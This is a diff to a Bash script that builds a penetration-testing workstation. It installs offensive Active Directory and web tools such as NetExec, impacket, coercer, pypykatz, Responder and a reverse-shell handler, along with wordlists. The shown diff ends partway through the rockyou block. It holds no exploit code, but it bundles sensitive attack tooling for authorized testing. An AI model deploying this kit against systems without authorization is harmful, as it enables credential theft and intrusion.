@@ -3,7 +3,7 @@
 # Automated Pentesting Environment Bootstrap
 # Debian/Ubuntu/Parrot Compatible
 # Author: Jamie Loring
-# Last updated: 2026-05-05
+# Last updated: 2026-12-06
 # ============================================
 # ============================================
 # DISCLAIMER: This tool is for authorized testing only.
@@ -155,6 +155,56 @@ safe_clone() {
     fi
 }
 
+# Resolve the download URL of a GitHub release asset.
+#   gh_release_asset <owner/repo> <regex matched against asset names>
+# Uses the GitHub API (set GITHUB_TOKEN to avoid the 60 req/hour anonymous limit).
+gh_release_asset() {
+    local repo="$1" pattern="$2"
+    local auth=()
+    [[ -n "${GITHUB_TOKEN:-}" ]] && auth=(-H "Authorization: Bearer $GITHUB_TOKEN")
+    curl -fsSL "${auth[@]}" "https://api.github.com/repos/$repo/releases/latest" 2>/dev/null \
+        | jq -r --arg re "$pattern" '.assets[]?.browser_download_url | select(test($re))' 2>/dev/null \
+        | head -n1 || true
+}
+
+# Download a GitHub release asset to a path.
+#   gh_release_download <owner/repo> <regex> <output path>
+gh_release_download() {
+    local repo="$1" pattern="$2" output="$3" url
+    url=$(gh_release_asset "$repo" "$pattern")
+    if [[ -z "$url" ]]; then
+        log_warn "No release asset matching '$pattern' in $repo"
+        return 1
+    fi
+    if curl -fsSL --retry 3 --connect-timeout 30 "$url" -o "$output"; then
+        return 0
+    fi
+    log_warn "Download failed: $url"
+    rm -f "$output"
+    return 1
+}
+
+# Install an apt package only if the distro's repos actually carry it.
+apt_install_if_available() {
+    local pkg
+    for pkg in "$@"; do
+        if package_installed "$pkg"; then
+            log_skip "$pkg already installed"
+        elif apt-cache show "$pkg" &>/dev/null; then
+            apt-get install "${APT_OPTS[@]}" "$pkg" 2>&1 | tee -a "$LOG_FILE" \
+                && log_info "Installed: $pkg" || log_warn "Failed to install: $pkg (non-critical)"
+        else
+            return 1
+        fi
+    done
+    return 0
+}
+
+# Run a command as the target (non-root) user with a login environment.
+as_user() {
+    su - "$USERNAME" -c "$*"
+}
+
 # ============================================
 # WELCOME BANNER
 # ============================================
@@ -188,7 +238,7 @@ printf "${MAGENTA}                  by Jamie Loring${RESET}\n"
 printf "${NC}\n\n"
 
 # Check if running as 'user' account
-if [[ "$USER" == "user" ]] || [[ "$SUDO_USER" == "user" ]]; then
+if [[ "${USER:-}" == "user" ]] || [[ "${SUDO_USER:-}" == "user" ]]; then
     echo -e "${YELLOW}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
     echo -e "${YELLOW}                    IMPORTANT NOTICE                         ${NC}"
     echo -e "${YELLOW}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
@@ -535,11 +585,12 @@ log_section "Phase 3: Installing Core Packages"
 CORE_PACKAGES=(
     # Essential
     "curl" "wget" "git" "vim" "nano" "unzip" "p7zip-full" "software-properties-common"
-    "apt-transport-https" "ca-certificates" "gnupg" "lsb-release"
+    "apt-transport-https" "ca-certificates" "gnupg" "lsb-release" "jq"
     "pass" "gocryptfs"
 
-    # Dependencies for Python modules (aioquic, cryptography, etc.)
+    # Dependencies for Python modules (aioquic, cryptography, gmpy2, etc.)
     "libssl-dev" "python3-dev" "libffi-dev" "libxml2-dev" "libxslt1-dev" "libjpeg-dev" "libpq-dev"
+    "libgmp-dev" "libmpfr-dev" "libmpc-dev" "libkrb5-dev"
 
     # Shells
     "tmux"
@@ -548,7 +599,7 @@ CORE_PACKAGES=(
     "build-essential" "gcc" "g++" "make" "cmake" "pkg-config"
 
     # Python
-    "python3" "python3-pip" "python3-venv" "python3-dev" "pipx"
+    "python3" "python3-pip" "python3-venv" "pipx"
 
     # Ruby
     "ruby" "ruby-dev"
@@ -557,9 +608,11 @@ CORE_PACKAGES=(
     "nmap" "masscan" "netcat-traditional" "socat" "tcpdump" "wireshark" "tshark"
     "dnsutils" "whois" "ldap-utils" "openssl" "openvpn"
 
-    # Web tools
-    "curl" "wget" "nikto" "dirb"
-    "wfuzz" "sqlmap" "whatweb"
+    # Kerberos client + clock-skew fixes (KRB_AP_ERR_SKEW on AD boxes)
+    "krb5-user" "faketime"
+
+    # Web tools (dirb/wfuzz dropped: unmaintained, covered by ffuf/feroxbuster/gobuster)
+    "nikto" "sqlmap" "whatweb" "cewl"
 
     # Node.js (Playwright dependency + general tooling)
     "nodejs" "npm"
@@ -571,13 +624,13 @@ CORE_PACKAGES=(
     "gdb" "gdbserver" "ltrace" "strace" "patchelf" "nasm"
 
     # Forensics & steganography
-    "binwalk" "steghide" "exiftool" "foremost"
+    "binwalk" "steghide" "exiftool" "foremost" "pngcheck"
 
     # Cross-compilation (Windows exploits)
     "mingw-w64"
     "osslsigncode"
 
-    # Containers
+    # Containers (compose is needed for BloodHound CE)
     "docker.io"
 
     # Shell upgrade helper
@@ -596,7 +649,7 @@ for package in "${CORE_PACKAGES[@]}"; do
     if package_installed "$package"; then
         log_skip "$package already installed"
     else
-        if DEBIAN_FRONTEND=noninteractive apt-get install -y -qq "$package" 2>&1 | tee -a "$LOG_FILE"; then
+        if apt-get install "${APT_OPTS[@]}" "$package" 2>&1 | tee -a "$LOG_FILE"; then
             log_info "Installed: $package"
         else
             log_warn "Failed to install: $package (non-critical)"
@@ -604,18 +657,41 @@ for package in "${CORE_PACKAGES[@]}"; do
     fi
 done
 
-# Optional packages (may have dependency conflicts)
-OPTIONAL_PACKAGES=("smbclient" "cifs-utils")
+# Optional packages — names differ between Debian 12/13, Kali and Parrot, or the
+# package only exists in pentest-distro repos. Each entry is "pkg1|pkg2|...":
+# the first name the repos carry gets installed.
+OPTIONAL_PACKAGES=(
+    "smbclient"
+    "cifs-utils"
+    "docker-compose"
+    "ntpsec-ntpdate|ntpdate"
+    "freerdp3-x11|freerdp2-x11"
+    "seclists"
+    "wordlists"
+    "rustscan"
+    "wpscan"
+    "burpsuite"
+)
 log_info "Installing optional packages..."
-for package in "${OPTIONAL_PACKAGES[@]}"; do
-    if package_installed "$package"; then
-        log_skip "$package already installed"
-    else
-        DEBIAN_FRONTEND=noninteractive apt-get install -y -qq "$package" 2>&1 | tee -a "$LOG_FILE" && \
-            log_info "Installed: $package" || \
-            log_warn "Could not install: $package (optional, skipping)"
-    fi
+for entry in "${OPTIONAL_PACKAGES[@]}"; do
+    IFS='|' read -ra candidates <<< "$entry"
+    installed=false
+    for package in "${candidates[@]}"; do
+        if package_installed "$package"; then
+            log_skip "$package already installed"; installed=true; break
+        fi
+        if apt-cache show "$package" &>/dev/null; then
+            apt-get install "${APT_OPTS[@]}" "$package" 2>&1 | tee -a "$LOG_FILE" \
+                && log_info "Installed: $package" \
+                || log_warn "Could not install: $package (optional, skipping)"
+            installed=true; break
+        fi
+    done
+    $installed || log_skip "Not in repos: ${candidates[*]} (optional)"
 done
+
+# Docker daemon (BloodHound CE, throwaway services)
+systemctl enable --now docker 2>/dev/null || log_warn "Could not enable docker service"
 
 # ============================================
 # PHASE 4: USER ACCOUNT CONFIGURATION
@@ -710,15 +786,33 @@ fi
 # ============================================
 log_section "Phase 5: Installing Go with Proper PATH Configuration"
 
-# Install Go only if not already present
-if [[ -f "/usr/local/go/bin/go" ]]; then
-    log_skip "Go already installed: $(/usr/local/go/bin/go version)"
+# Install (or upgrade to) the latest stable Go. Tools like nuclei/httpx track
+# the newest Go release closely, so a pinned toolchain goes stale fast.
+GO_FALLBACK_VERSION="go1.27.4"
+case "$(dpkg --print-architecture)" in
+    arm64) GO_ARCH="arm64" ;;
+    *)     GO_ARCH="amd64" ;;
+esac
+GO_LATEST=$(curl -fsSL --connect-timeout 15 "https://go.dev/VERSION?m=text" 2>/dev/null | head -n1 || true)
+[[ "$GO_LATEST" =~ ^go[0-9]+\.[0-9]+(\.[0-9]+)?$ ]] || GO_LATEST="$GO_FALLBACK_VERSION"
+GO_CURRENT=""
+[[ -x /usr/local/go/bin/go ]] && GO_CURRENT=$(/usr/local/go/bin/go env GOVERSION 2>/dev/null || true)
+
+if [[ "$GO_CURRENT" == "$GO_LATEST" ]]; then
+    log_skip "Go already current: $GO_CURRENT"
+elif [[ -n "$GO_CURRENT" ]] && [[ "$(printf '%s\n%s\n' "$GO_CURRENT" "$GO_LATEST" | sort -V | tail -n1)" == "$GO_CURRENT" ]]; then
+    log_skip "Go $GO_CURRENT is newer than $GO_LATEST — leaving it"
 else
-    log_info "Installing Go 1.23.3..."
-    cd /tmp
-    wget -q https://go.dev/dl/go1.23.3.linux-amd64.tar.gz
-    tar -C /usr/local -xzf go1.23.3.linux-amd64.tar.gz
-    rm go1.23.3.linux-amd64.tar.gz
+    log_info "Installing Go $GO_LATEST (was: ${GO_CURRENT:-none})..."
+    GO_TARBALL="/tmp/$GO_LATEST.linux-$GO_ARCH.tar.gz"
+    if curl -fsSL --retry 3 "https://go.dev/dl/$GO_LATEST.linux-$GO_ARCH.tar.gz" -o "$GO_TARBALL"; then
+        # Go's docs require removing the old tree first — extracting over it breaks the toolchain
+        rm -rf /usr/local/go
+        tar -C /usr/local -xzf "$GO_TARBALL"
+        rm -f "$GO_TARBALL"
+    else
+        log_error "Failed to download Go $GO_LATEST"
+    fi
 fi
 
 # Layer 1: /etc/environment (system-wide)
@@ -960,106 +1054,109 @@ log_section "Phase 7: Installing Python Tools"
 # Ensure pipx in PATH
 export PATH="$USER_HOME/.local/bin:$PATH"
 
-# System-wide Python tools
-PYTHON_TOOLS=(
-    "impacket"
-    "bloodhound"
-    "bloodyAD"
-    "mitm6"
+# ---------------------------------------------------------------------------
+# Two tiers:
+#  1. LIBRARIES (global pip) — things exploit PoCs `import`: pwntools, impacket,
+#     requests... These must be importable by plain `python3`.
+#  2. CLI TOOLS (pipx) — NetExec, Certipy, bloodyAD, etc. each pin their own
+#     dependency versions (often a forked impacket). Installing them into the
+#     system interpreter makes them fight each other and Parrot's own python3-*
+#     packages, so each gets an isolated venv via pipx. This is what the
+#     upstream projects themselves recommend.
+# ---------------------------------------------------------------------------
+
+# pip distribution names (not import names) — checked with `pip3 show`
+PYTHON_LIBS=(
+    # AD / Windows protocol libraries used by PoCs and the cloned helper repos
+    "impacket" "minikerberos" "ldap3"
     # Binary exploitation
     "pwntools"
-    "pycryptodome"
+    # Crypto CTF staples
+    "pycryptodome" "gmpy2" "z3-solver"
     # Network/packet crafting
     "scapy"
     # Web callbacks & scripting
-    "flask"
-    "paramiko"
-    "PyJWT"
-    "requests"
-    "beautifulsoup4"
-    "lxml"
-    # OSCP/CTF utilities
-    "pyOpenSSL"
-    "python-dotenv"
+    "flask" "paramiko" "PyJWT" "requests" "beautifulsoup4" "lxml"
+    # Misc utilities
+    "pyOpenSSL" "python-dotenv"
     # Model Context Protocol SDK (build Claude MCP servers)
     "mcp"
-    # Pure-Python mimikatz — parses lsass/memory dumps, no target execution needed
-    "pypykatz"
 )
 
-log_info "Installing Python tools (system-wide)..."
-for tool in "${PYTHON_TOOLS[@]}"; do
-    if python3 -c "import $tool" 2>/dev/null; then
-        log_skip "$tool already installed"
+log_info "Installing Python libraries (system-wide)..."
+for lib in "${PYTHON_LIBS[@]}"; do
+    if pip3 show "$lib" &>/dev/null; then
+        log_skip "$lib already installed"
+    elif pip3 install --break-system-packages "$lib" 2>&1 | tee -a "$LOG_FILE"; then
+        log_info "Installed: $lib"
     else
-        if pip3 install --break-system-packages "$tool" 2>&1 | tee -a "$LOG_FILE"; then
-            log_info "Installed: $tool"
-        else
-            log_warn "Failed to install: $tool"
-        fi
+        log_warn "Failed to install: $lib"
     fi
 done
 
-# NetExec - special case (git install)
-log_info "Installing NetExec..."
-if command_exists netexec || command_exists nxc; then
-    log_skip "NetExec already installed"
-else
-    if pip3 install --break-system-packages git+https://github.com/Pennyw0rth/NetExec 2>&1 | tee -a "$LOG_FILE"; then
-        log_success "NetExec installed"
-    else
-        log_warn "Failed to install NetExec (non-critical)"
+# Migration: CLI tools that older ShellShock versions pip-installed globally now
+# live in pipx. Remove the global copies so the pipx versions win on PATH.
+# (open-interpreter was dropped: no release since Oct 2024, huge dep tree.)
+for legacy in netexec bloodhound bloodyAD mitm6 pypykatz open-interpreter; do
+    if pip3 show "$legacy" &>/dev/null; then
+        log_info "Removing legacy global pip install: $legacy (moving to pipx)"
+        pip3 uninstall -y --break-system-packages "$legacy" 2>&1 | tee -a "$LOG_FILE" || true
     fi
-fi
-
-# open-interpreter - special case (pip name != import name)
-log_info "Installing open-interpreter..."
-if python3 -c "import interpreter" 2>/dev/null; then
-    log_skip "open-interpreter already installed"
-else
-    if pip3 install --break-system-packages open-interpreter 2>&1 | tee -a "$LOG_FILE"; then
-        log_success "open-interpreter installed"
-    else
-        log_warn "Failed to install open-interpreter (non-critical)"
-    fi
-fi
+done
 
 # pipx-based tools (isolated)
 log_info "Installing pipx tools..."
 
-# Ensure pipx is actually installed before trying to use it
 if ! command_exists pipx; then
     log_warn "pipx not found, attempting to install..."
-    apt-get install -y pipx 2>&1 | tee -a "$LOG_FILE" || \
+    apt-get install "${APT_OPTS[@]}" pipx 2>&1 | tee -a "$LOG_FILE" || \
     pip3 install --break-system-packages pipx 2>&1 | tee -a "$LOG_FILE" || \
     log_warn "pipx install failed — skipping pipx tools"
 fi
 
 if command_exists pipx; then
-    su - "$USERNAME" -c "pipx ensurepath"
+    as_user "pipx ensurepath" &>/dev/null || true
 
+    # "package-name|install spec" — spec defaults to the package name
     PIPX_TOOLS=(
+        # Active Directory
+        "netexec|git+https://github.com/Pennyw0rth/NetExec"
+        "impacket"                       # secretsdump.py, GetUserSPNs.py, ... (aliased in shellshock_env)
+        "certipy-ad"
+        "bloodyAD"
+        "bloodhound-ce"                  # bloodhound-ce-python — collector for BloodHound CE (legacy bloodhound.py output won't import)
         "ldapdomaindump"
         "sprayhound"
-        "certipy-ad"
+        "mitm6"
+        "coercer"                        # PetitPotam/DFSCoerce/PrinterBug in one tool
+        "donpapi"                        # domain-wide DPAPI secret harvesting
+        "pypykatz"                       # pure-Python mimikatz: parse lsass dumps offline
+        "powerview"                      # powerview.py — PowerView from Linux over LDAP
+        "evil-winrm-py"                  # Python WinRM shell: NTLM/PtH/Kerberos, more stable than the gem
+        "enum4linux-ng|git+https://github.com/cddmp/enum4linux-ng"
+        # Shells & file transfer
+        "penelope-shell-handler"         # penelope — auto-upgrading reverse shell handler
+        "uploadserver"                   # python3 -m http.server with an upload endpoint
+        # Web
+        "git-dumper"                     # dump exposed .git directories
+        "arjun"                          # HTTP parameter discovery
+        # Binary exploitation
         "ROPgadget"
         "ropper"
-        # crackmapexec is EOL — superseded by NetExec (nxc), already installed above
-        # Coercion attacks (PetitPotam/DFSCoerce/PrinterBug/etc in one tool)
-        "coercer"
-        # Domain-wide automated DPAPI secret harvesting
-        "donpapi"
+        # Forensics
+        "volatility3"
     )
 
-    for tool in "${PIPX_TOOLS[@]}"; do
-        if su - "$USERNAME" -c "pipx list" | grep -q "$tool"; then
-            log_skip "$tool already installed via pipx"
+    PIPX_INSTALLED=$(as_user "pipx list --short" 2>/dev/null | awk '{print tolower($1)}' || true)
+    for entry in "${PIPX_TOOLS[@]}"; do
+        IFS='|' read -r pkg spec <<< "$entry"
+        spec="${spec:-$pkg}"
+        if grep -qx "${pkg,,}" <<< "$PIPX_INSTALLED"; then
+            log_skip "$pkg already installed via pipx"
+        elif as_user "pipx install '$spec'" 2>&1 | tee -a "$LOG_FILE"; then
+            log_info "Installed via pipx: $pkg"
         else
-            if su - "$USERNAME" -c "pipx install $tool" 2>&1 | tee -a "$LOG_FILE"; then
-                log_info "Installed via pipx: $tool"
-            else
-                log_warn "Failed to install via pipx: $tool"
-            fi
+            log_warn "Failed to install via pipx: $pkg"
         fi
     done
 else
@@ -1068,53 +1165,35 @@ fi
 
 # Playwright — browser automation for XSS-bot and headless browser challenges
 log_info "Installing Playwright..."
-if python3 -c "import playwright" 2>/dev/null; then
+if pip3 show playwright &>/dev/null; then
     log_skip "Playwright already installed"
 else
     if pip3 install --break-system-packages playwright 2>&1 | tee -a "$LOG_FILE"; then
         log_info "Installing Playwright Chromium browser and system deps..."
-        # Try as user first (browsers install to ~/.cache), fall back to root
-        if su - "$USERNAME" -c "playwright install chromium --with-deps" 2>&1 | tee -a "$LOG_FILE"; then
+        # System deps need root; the browser itself goes into the user's ~/.cache
+        playwright install-deps chromium 2>&1 | tee -a "$LOG_FILE" || true
+        if as_user "playwright install chromium" 2>&1 | tee -a "$LOG_FILE"; then
             log_success "Playwright + Chromium installed"
         else
-            log_warn "playwright install chromium failed — run 'playwright install chromium --with-deps' after login"
+            log_warn "playwright install chromium failed — run 'playwright install chromium' after login"
         fi
     else
         log_warn "Failed to install Playwright (non-critical)"
     fi
 fi
 
-# gMSADumper — Group Managed Service Account password dumping
+# gMSADumper — Group Managed Service Account password dumping (uses global impacket/ldap3)
 log_info "Installing gMSADumper..."
-if [[ -d "$USER_HOME/tools/repos/gMSADumper" ]]; then
-    log_skip "gMSADumper already cloned"
-else
-    if safe_clone "https://github.com/micahvandeusen/gMSADumper.git" "$USER_HOME/tools/repos/gMSADumper" "gMSADumper"; then
-        pip3 install --break-system-packages impacket 2>/dev/null | tee -a "$LOG_FILE" || true
-        log_success "gMSADumper installed"
-    else
-        log_warn "Failed to clone gMSADumper (non-critical)"
-    fi
-fi
+safe_clone "https://github.com/micahvandeusen/gMSADumper.git" "$USER_HOME/tools/repos/gMSADumper" \
+    || log_warn "Failed to clone gMSADumper (non-critical)"
 
-# Add gMSADumper to PATH via symlink
-if [[ -f "$USER_HOME/tools/repos/gMSADumper/gMSADumper.py" ]] && [[ ! -f "/usr/local/bin/gMSADumper" ]]; then
-    ln -sf "$USER_HOME/tools/repos/gMSADumper/gMSADumper.py" /usr/local/bin/gMSADumper
-    chmod +x /usr/local/bin/gMSADumper
-fi
-
-# PKINITtools — Kerberos PKINIT + AD CS relaying (UnPAC-the-hash, completes the certipy-ad story)
+# PKINITtools — PKINIT / UnPAC-the-hash (completes the certipy-ad story)
 log_info "Installing PKINITtools..."
-if [[ -d "$USER_HOME/tools/repos/PKINITtools" ]]; then
-    log_skip "PKINITtools already cloned"
+if safe_clone "https://github.com/dirkjanm/PKINITtools.git" "$USER_HOME/tools/repos/PKINITtools"; then
+    pip3 install --break-system-packages -r "$USER_HOME/tools/repos/PKINITtools/requirements.txt" 2>&1 | tee -a "$LOG_FILE" || \
+        log_warn "PKINITtools requirements install had issues (non-critical)"
 else
-    if safe_clone "https://github.com/dirkjanm/PKINITtools.git" "$USER_HOME/tools/repos/PKINITtools" "PKINITtools"; then
-        pip3 install --break-system-packages -r "$USER_HOME/tools/repos/PKINITtools/requirements.txt" 2>&1 | tee -a "$LOG_FILE" || \
-            log_warn "PKINITtools requirements install had issues (non-critical)"
-        log_success "PKINITtools installed"
-    else
-        log_warn "Failed to clone PKINITtools (non-critical)"
-    fi
+    log_warn "Failed to clone PKINITtools (non-critical)"
 fi
 
 # ============================================
@@ -1123,16 +1202,17 @@ fi
 log_section "Phase 8: Installing Ruby Tools"
 
 RUBY_TOOLS=(
-    "evil-winrm"
+    "evil-winrm"     # classic WinRM shell (evil-winrm-py is installed via pipx as well)
     "one_gadget"
     "haiti-hash"
+    "zsteg"          # PNG/BMP LSB stego detection (CTF staple)
 )
 
 for tool in "${RUBY_TOOLS[@]}"; do
     if gem list -i "$tool" &>/dev/null; then
         log_skip "$tool already installed"
     else
-        if gem install "$tool" 2>&1 | tee -a "$LOG_FILE"; then
+        if gem install --no-document "$tool" 2>&1 | tee -a "$LOG_FILE"; then
             log_info "Installed: $tool"
         else
             log_warn "Failed to install: $tool"
@@ -1145,7 +1225,9 @@ done
 # ============================================
 log_section "Phase 9: Installing Go Security Tools"
 
-# Array of Go tools with full package paths
+# Go tools with full package paths. ligolo-ng is NOT here: `go install` of it
+# produces a binary literally named "proxy" and no agents — it's pulled from
+# GitHub releases in Phase 10 instead (proxy + Linux/Windows agents).
 declare -A GO_TOOLS=(
     ["httpx"]="github.com/projectdiscovery/httpx/cmd/httpx@latest"
     ["subfinder"]="github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest"
@@ -1155,17 +1237,33 @@ declare -A GO_TOOLS=(
     ["gobuster"]="github.com/OJ/gobuster/v3@latest"
     ["kerbrute"]="github.com/ropnop/kerbrute@latest"
     ["chisel"]="github.com/jpillora/chisel@latest"
-    ["ligolo-ng"]="github.com/nicocha30/ligolo-ng/cmd/proxy@latest"
     # OOB interaction detection (like Burp Collaborator, free)
     ["interactsh-client"]="github.com/projectdiscovery/interactsh/cmd/interactsh-client@latest"
     # Web crawler
     ["katana"]="github.com/projectdiscovery/katana/cmd/katana@latest"
     # Fast port scanner (PD suite)
     ["naabu"]="github.com/projectdiscovery/naabu/v2/cmd/naabu@latest"
-    # JS secret finder
+    # Pattern grep + dedupe helpers
     ["gf"]="github.com/tomnomnom/gf@latest"
     ["anew"]="github.com/tomnomnom/anew@latest"
 )
+
+# naabu needs libpcap headers to build
+package_installed libpcap-dev || apt-get install "${APT_OPTS[@]}" libpcap-dev 2>&1 | tee -a "$LOG_FILE" || true
+
+# Write the list where tools-update.sh can read it, so the updater and the
+# installer never drift apart again.
+SHELLSHOCK_CONF="$USER_HOME/.config/shellshock"
+mkdir -p "$SHELLSHOCK_CONF"
+: > "$SHELLSHOCK_CONF/go-tools.list"
+for tool_name in "${!GO_TOOLS[@]}"; do
+    echo "$tool_name ${GO_TOOLS[$tool_name]%@latest}" >> "$SHELLSHOCK_CONF/go-tools.list"
+done
+sort -o "$SHELLSHOCK_CONF/go-tools.list" "$SHELLSHOCK_CONF/go-tools.list"
+chown -R "$USERNAME":"$USERNAME" "$SHELLSHOCK_CONF"
+
+# Older ShellShock versions built ligolo-ng's proxy via go install as ~/go/bin/proxy
+[[ -f "$USER_HOME/go/bin/proxy" ]] && rm -f "$USER_HOME/go/bin/proxy" && log_info "Removed legacy ~/go/bin/proxy (ligolo-ng now installed from releases)"
 
 log_info "Installing Go tools (this may take a while)..."
 for tool_name in "${!GO_TOOLS[@]}"; do
@@ -1174,7 +1272,7 @@ for tool_name in "${!GO_TOOLS[@]}"; do
         log_skip "$tool_name already installed"
     else
         log_info "Installing $tool_name..."
-        if su - "$USERNAME" -c "export PATH=/usr/local/go/bin:\$HOME/go/bin:\$PATH && go install -v $tool_path" 2>&1 | tee -a "$LOG_FILE"; then
+        if as_user "export PATH=/usr/local/go/bin:\$HOME/go/bin:\$PATH && go install $tool_path" 2>&1 | tee -a "$LOG_FILE"; then
             log_success "$tool_name installed"
         else
             log_warn "Failed to install $tool_name"
@@ -1189,170 +1287,170 @@ log_section "Phase 10: Repositories, Wordlists & Quick Access"
 
 # Clone essential repositories
 REPOS=(
-    "https://github.com/danielmiessler/SecLists.git|SecLists"
-    "https://github.com/brightio/penelope.git|penelope"
     "https://github.com/swisskyrepo/PayloadsAllTheThings.git|PayloadsAllTheThings"
-    # Responder — aliased in shellshock_env, must exist at tools/repos/Responder
+    # Responder — not pip-installable; aliased in shellshock_env (needs root)
     "https://github.com/lgandx/Responder.git|Responder"
-    # enum4linux-ng — aliased in shellshock_env, must exist at tools/repos/enum4linux-ng
-    "https://github.com/cddmp/enum4linux-ng.git|enum4linux-ng"
-    # pwndbg — GDB plugin for binary exploitation
-    "https://github.com/pwndbg/pwndbg.git|pwndbg"
     # PEASS-ng for easy updates (linpeas/winpeas source)
-    "https://github.com/carlospolop/PEASS-ng.git|PEASS-ng"
+    "https://github.com/peass-ng/PEASS-ng.git|PEASS-ng"
 )
+# penelope and enum4linux-ng are now pipx installs; pwndbg uses its official
+# installer below. Existing clones from older versions are left in place.
 
 log_info "Cloning essential repositories..."
 for repo_entry in "${REPOS[@]}"; do
     IFS='|' read -r url name <<< "$repo_entry"
-    safe_clone "$url" "$USER_HOME/tools/repos/$name"
+    safe_clone "$url" "$USER_HOME/tools/repos/$name" || true
 done
 
-# Install SecLists via apt if available
-log_info "Installing SecLists via apt..."
-if apt-cache show seclists &>/dev/null; then
-    if ! dpkg -l seclists 2>/dev/null | grep -q "^ii"; then
-        DEBIAN_FRONTEND=noninteractive apt-get install -y -qq seclists 2>&1 | tee -a "$LOG_FILE" || log_warn "SecLists apt package not available"
-
-        # Move from apt location to our tools location
-        if [[ -d "/usr/share/seclists" ]] && [[ ! -d "$USER_HOME/tools/repos/SecLists" ]]; then
-            log_info "Moving SecLists from /usr/share/seclists to tools/repos..."
-            cp -r /usr/share/seclists "$USER_HOME/tools/repos/SecLists"
-            chown -R "$USERNAME":"$USERNAME" "$USER_HOME/tools/repos/SecLists"
-            log_success "SecLists moved to tools/repos"
-        fi
-    else
-        log_skip "SecLists already installed via apt"
-    fi
-else
-    log_info "SecLists apt package not available, using git clone"
+# Responder Python deps (netifaces, aioquic) — the distro package covers these
+# when available, otherwise install from its requirements.txt
+if [[ -f "$USER_HOME/tools/repos/Responder/requirements.txt" ]]; then
+    pip3 install --break-system-packages -r "$USER_HOME/tools/repos/Responder/requirements.txt" 2>&1 | tee -a "$LOG_FILE" \
+        || log_warn "Responder requirements had issues (non-critical)"
 fi
 
-# Symlink SecLists to wordlists
+# SecLists — prefer the distro package (installed in Phase 3 when available) and
+# symlink it; only git-clone when the package doesn't exist. Doing both, as older
+# versions did, left ~2 GB of duplicate wordlists on disk.
+SECLISTS_PATH="$USER_HOME/tools/repos/SecLists"
+if [[ -e "$SECLISTS_PATH" ]]; then
+    log_skip "SecLists already present at $SECLISTS_PATH"
+elif [[ -d /usr/share/seclists ]]; then
+    ln -s /usr/share/seclists "$SECLISTS_PATH"
+    log_success "SecLists linked from distro package (/usr/share/seclists)"
+else
+    log_info "SecLists distro package unavailable — cloning (large download)..."
+    safe_clone "https://github.com/danielmiessler/SecLists.git" "$SECLISTS_PATH" || log_warn "SecLists clone failed"
+fi
 
 # Create quick-access wordlist symlinks for common fuzzing tasks
 log_info "Creating wordlist quick-access symlinks..."
-SECLISTS_PATH="$USER_HOME/tools/repos/SecLists"
-
+link_wordlist() {
+    local src="$SECLISTS_PATH/$1" dest="$USER_HOME/wordlists/$2"
+    [[ -f "$src" ]] && ln -sfn "$src" "$dest"
+    return 0
+}
 # Directory/file fuzzing
-ln -sf "$SECLISTS_PATH/Discovery/Web-Content/common.txt" "$USER_HOME/wordlists/common-dirs.txt"
-ln -sf "$SECLISTS_PATH/Discovery/Web-Content/big.txt" "$USER_HOME/wordlists/big-dirs.txt"
-ln -sf "$SECLISTS_PATH/Discovery/Web-Content/raft-medium-directories.txt" "$USER_HOME/wordlists/medium-dirs.txt"
-ln -sf "$SECLISTS_PATH/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt" "$USER_HOME/wordlists/dirbuster-medium.txt"
-ln -sf "$SECLISTS_PATH/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-small.txt" "$USER_HOME/wordlists/dirbuster-small.txt"
-
+link_wordlist "Discovery/Web-Content/common.txt"                                   common-dirs.txt
+link_wordlist "Discovery/Web-Content/big.txt"                                      big-dirs.txt
+link_wordlist "Discovery/Web-Content/raft-medium-directories.txt"                  medium-dirs.txt
+link_wordlist "Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt" dirbuster-medium.txt
+link_wordlist "Discovery/Web-Content/DirBuster-2007_directory-list-2.3-small.txt"  dirbuster-small.txt
 # Parameter fuzzing
-ln -sf "$SECLISTS_PATH/Discovery/Web-Content/burp-parameter-names.txt" "$USER_HOME/wordlists/params.txt"
-
-# Subdomain enumeration
-if [[ -f "$SECLISTS_PATH/Discovery/DNS/subdomains-top1million-5000.txt" ]]; then
-    ln -sf "$SECLISTS_PATH/Discovery/DNS/subdomains-top1million-5000.txt" "$USER_HOME/wordlists/subdomains-5k.txt"
-fi
-if [[ -f "$SECLISTS_PATH/Discovery/DNS/subdomains-top1million-20000.txt" ]]; then
-    ln -sf "$SECLISTS_PATH/Discovery/DNS/subdomains-top1million-20000.txt" "$USER_HOME/wordlists/subdomains-20k.txt"
-fi
-
-# VHost fuzzing
-if [[ -f "$SECLISTS_PATH/Discovery/DNS/namelist.txt" ]]; then
-    ln -sf "$SECLISTS_PATH/Discovery/DNS/namelist.txt" "$USER_HOME/wordlists/vhosts.txt"
-fi
+link_wordlist "Discovery/Web-Content/burp-parameter-names.txt"                     params.txt
+# Subdomain / vhost enumeration
+link_wordlist "Discovery/DNS/subdomains-top1million-5000.txt"                      subdomains-5k.txt
+link_wordlist "Discovery/DNS/subdomains-top1million-20000.txt"                     subdomains-20k.txt
+link_wordlist "Discovery/DNS/namelist.txt"                                         vhosts.txt
 
 chown -h "$USERNAME":"$USERNAME" "$USER_HOME/wordlists"/*.txt 2>/dev/null || true
 log_success "Wordlist quick-access symlinks created"
 if [[ ! -L "$USER_HOME/wordlists/SecLists" ]]; then
-    ln -s "$USER_HOME/tools/repos/SecLists" "$USER_HOME/wordlists/SecLists"
+    ln -s "$SECLISTS_PATH" "$USER_HOME/wordlists/SecLists"
     log_info "Symlinked SecLists to wordlists directory"
 fi
 
-# Extract rockyou.txt
-if [[ -f "/usr/share/wordlists/rockyou.txt.gz" ]] && [[ ! -f "$USER_HOME/wordlists/rockyou.txt" ]]; then
-    log_info "Extracting rockyou.txt..."
+# rockyou.txt — from the distro 'wordlists' package, falling back to SecLists' copy
+if [[ -s "$USER_HOME/wordlists/rockyou.txt" ]]; then
+    log_skip "rockyou.txt already present"
+elif [[ -f /usr/share/wordlists/rockyou.txt.gz ]]; then
     gunzip -c /usr/share/wordlists/rockyou.txt.gz > "$USER_HOME/wordlists/rockyou.txt"
     log_success "rockyou.txt extracted"
-elif [[ -f "$USER_HOME/wordlists/rockyou.txt" ]]; then
-    log_skip "rockyou.txt already present"
